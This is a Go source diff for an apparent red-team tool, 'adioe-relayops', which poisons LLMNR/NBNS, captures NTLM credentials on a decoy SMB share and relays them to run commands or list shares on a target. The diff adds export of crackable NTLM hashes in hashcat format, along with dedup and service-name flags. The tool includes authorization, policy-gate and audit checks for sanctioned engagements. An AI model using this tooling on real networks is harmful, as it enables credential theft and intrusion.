@@ -11,6 +11,7 @@ import (
 	"io"
 	"net"
 	"os"
+	"path/filepath"
 	"strconv"
 	"strings"
 	"sync"
@@ -27,6 +28,11 @@ import (
 )
 
 func Run(args []string, stdout, stderr io.Writer) int {
+	rest, ok := cli.PrepareGlobalArgs(args, stderr)
+	if !ok {
+		return cli.ExitUsage
+	}
+	args = rest
 	if len(args) == 0 {
 		usage(stderr)
 		return cli.ExitUsage
@@ -56,12 +62,16 @@ func usage(w io.Writer) {
 
 Usage:
   adioe-relayops poison [flags] --llmnr-addr <ip> --llmnr-ip <ip> [--nbns-addr <addr> --nbns-ip <ip>] --name <name>
-  adioe-relayops listen [flags] --listen <addr> [--output <jsonl>]
+  adioe-relayops listen [flags] --listen <addr> [--output <jsonl>] [--export-hashes]
   adioe-relayops relay  [flags] --listen <addr> --target <ip> --action shares|exec|local-admins
                           (or --transport rpc --uuid <UUID> --opnum <n> --stub <hex>)
   adioe-relayops version
 
-Common flags: -w/--workspace <engagement>, --authorized, --dry-run, --duration <duration>.
+Common flags: -w/--workspace <engagement>, --authorized, --dry-run, --duration <duration>,
+  --debug, --quiet, --no-color, --save-secrets, --fail-on <severity>.
+Relay flags: --no-dedup, --service-name <name> (default AdioeRelay, removed after exec),
+  --export-hashes [--hashcat-output <file>].
+Secret flags: --export-hashes on decoy/listen emits crackable 5500/5600 lines (default off).
 Exit codes: 0 ok, 1 error, 2 usage, 3 policy denied, 4 verification failed.
 `)
 }
@@ -260,6 +270,7 @@ func runListen(args []string, stdout, stderr io.Writer) int {
 	output := fs.String("output", "", "JSONL output file")
 	serverName := fs.String("name", "DECOY", "server name")
 	domain := fs.String("domain", "LAB", "domain name")
+	exportHashes := fs.Bool("export-hashes", false, "include crackable NTLM hashcat lines (5500/5600) in JSONL output")
 	if err := cli.ParseInterspersed(fs, args); err != nil {
 		return cli.ExitUsage
 	}
@@ -289,7 +300,7 @@ func runListen(args []string, stdout, stderr io.Writer) int {
 		}
 		writer := &eventWriter{file: file, stderr: stderr}
 		audits := &eventAudit{stderr: stderr}
-		sensor, err := smb.StartSensor(smb.SensorOptions{SMB2Addr: bindAddr, ServerName: *serverName, DomainName: *domain, Shares: map[string]map[string]string{"Public": {"readme.txt": "decoy"}}, OnCredential: func(c smb.CredentialView) {
+		sensor, err := smb.StartSensor(smb.SensorOptions{SMB2Addr: bindAddr, ServerName: *serverName, DomainName: *domain, Shares: map[string]map[string]string{"Public": {"readme.txt": "decoy"}}, ExportHashes: *exportHashes, OnCredential: func(c smb.CredentialView) {
 			writer.encode(map[string]any{"type": "ntlm_capture", "credential": c})
 			audits.append(w, corews.AuditRecord{CapabilityID: "operate.relayops.capture", Mutation: string(model.MutationRead), Profile: w.Profile, Targets: []string{c.RemoteAddr}, Result: "captured " + c.Domain + "\\" + c.Username})
 		}})
@@ -327,6 +338,10 @@ func runRelay(args []string, stdout, stderr io.Writer) int {
 	minor := fs.Uint("minor", 0, "DCE/RPC minor version")
 	opnum := fs.Uint("opnum", 0, "DCE/RPC opnum")
 	stubHex := fs.String("stub", "", "DCE/RPC stub hex")
+	serviceName := fs.String("service-name", "AdioeRelay", "temporary service name for exec action")
+	noDedup := fs.Bool("no-dedup", false, "relay duplicate (domain,username,target) attempts")
+	exportHashes := fs.Bool("export-hashes", false, "write crackable NTLM hashcat lines (5500/5600) to a 0600 file")
+	hashcatOutput := fs.String("hashcat-output", "", "hashcat output file (default <workspace>/exports/relay-hashes.txt)")
 	confirmed := fs.Bool("confirm", false, "confirm destructive relay action")
 	if err := cli.ParseInterspersed(fs, args); err != nil {
 		return cli.ExitUsage
@@ -355,6 +370,10 @@ func runRelay(args []string, stdout, stderr io.Writer) int {
 	}
 	if *transport == "rpc" && strings.TrimSpace(*uuid) == "" {
 		fmt.Fprintln(stderr, "error: --uuid is required for RPC relay")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(*hashcatOutput) != "" && !*exportHashes {
+		fmt.Fprintln(stderr, "error: --hashcat-output requires --export-hashes")
 		return cli.ExitUsage
 	}
 	stub, err := hex.DecodeString(strings.TrimSpace(*stubHex))
@@ -402,23 +421,53 @@ func runRelay(args []string, stdout, stderr io.Writer) int {
 		}
 		writer := &eventWriter{file: file, stderr: stderr}
 		audits := &eventAudit{stderr: stderr}
+		hashPath := ""
+		if *exportHashes {
+			hashPath = strings.TrimSpace(*hashcatOutput)
+			if hashPath == "" {
+				hashPath = filepath.Join(w.Path(), "exports", "relay-hashes.txt")
+			}
+		}
+		var hashMu sync.Mutex
+		var hashLines []string
 		relay, err := smb.StartRelay(smb.RelayOptions{ListenAddr: bindAddr, TargetHost: pinnedTarget, Action: *action, Command: *command, AuthorizePort: func(_ string, port int) error {
 			_, err := (&policy.Gate{}).AuthorizePort(w, targetEP, port)
 			return err
 		}, OnEvent: func(e smb.RelayEvent) {
+			if hashPath != "" && e.HashcatLine != "" {
+				hashMu.Lock()
+				hashLines = append(hashLines, e.HashcatLine)
+				hashMu.Unlock()
+			}
 			writer.encode(e)
 			audits.append(w, corews.AuditRecord{CapabilityID: "operate.relayops.relay.event", Mutation: string(model.MutationWrite), Profile: w.Profile, Targets: []string{*target}, Result: e.Identity + " " + e.Result})
-		}, Transport: *transport, RPCPort: *rpcPort, InterfaceUUID: *uuid, InterfaceMajor: uint16(*major), InterfaceMinor: uint16(*minor), Opnum: uint16(*opnum), Stub: stub})
+		}, Transport: *transport, RPCPort: *rpcPort, InterfaceUUID: *uuid, InterfaceMajor: uint16(*major), InterfaceMinor: uint16(*minor), Opnum: uint16(*opnum), Stub: stub, NoDedup: *noDedup, ServiceName: *serviceName, ExportHashes: *exportHashes})
 		if err != nil {
 			return "", nil, err
 		}
 		defer relay.Close()
 		cli.WaitDuration(c.duration)
-		eventErr := errors.Join(audits.err(), writer.err())
+		hashMu.Lock()
+		lines := append([]string(nil), hashLines...)
+		hashMu.Unlock()
+		var hashWriteErr error
+		if hashPath != "" {
+			payload := []byte{}
+			if len(lines) > 0 {
+				payload = []byte(strings.Join(lines, "\n") + "\n")
+			}
+			if err := fsutil.WriteFileAtomic0600(hashPath, payload); err != nil {
+				hashWriteErr = fmt.Errorf("write hashcat output: %w", err)
+			}
+		}
+		eventErr := errors.Join(audits.err(), writer.err(), hashWriteErr)
 		result := audits.result("relay listener stopped")
 		var artifacts []string
 		if *output != "" {
-			artifacts = []string{*output}
+			artifacts = append(artifacts, *output)
+		}
+		if hashPath != "" {
+			artifacts = append(artifacts, hashPath)
 		}
 		if eventErr != nil {
 			return result, artifacts, eventErr
